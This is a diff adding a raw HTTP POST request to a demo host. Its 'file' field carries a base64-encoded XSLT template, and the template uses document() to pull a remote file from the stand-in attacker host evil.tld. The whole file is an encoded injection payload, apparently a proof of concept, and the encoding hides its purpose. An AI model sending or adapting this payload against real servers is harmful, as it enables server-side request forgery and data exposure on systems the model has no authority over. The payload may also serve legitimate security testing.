@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 133
+Connection: close
+
+file=PHhzbDp0ZW1wbGF0ZSBtYXRjaD0iLyI+PHhzbDpjb3B5LW9mIHNlbGVjdD0iZG9jdW1lbnQoJ2h0dHA6Ly9ldmlsLnRsZC94LnhtbCcpIi8+PC94c2w6dGVtcGxhdGU+
